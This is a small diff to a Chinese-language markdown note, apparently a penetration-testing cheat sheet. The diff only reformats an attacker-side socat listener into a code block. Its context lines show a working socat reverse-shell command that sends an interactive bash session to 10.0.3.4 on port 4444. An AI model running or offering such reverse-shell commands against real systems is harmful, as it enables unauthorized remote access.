@@ -13,7 +13,8 @@
 `socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:10.0.3.4:4444`
 
 攻击者监听：
-`socat file:`tty`,raw,echo=0 tcp-listen:4444`
-
+```
+socat file:`tty`,raw,echo=0 tcp-listen:4444
+```
 
 https://www.4hou.com/technology/6248.html
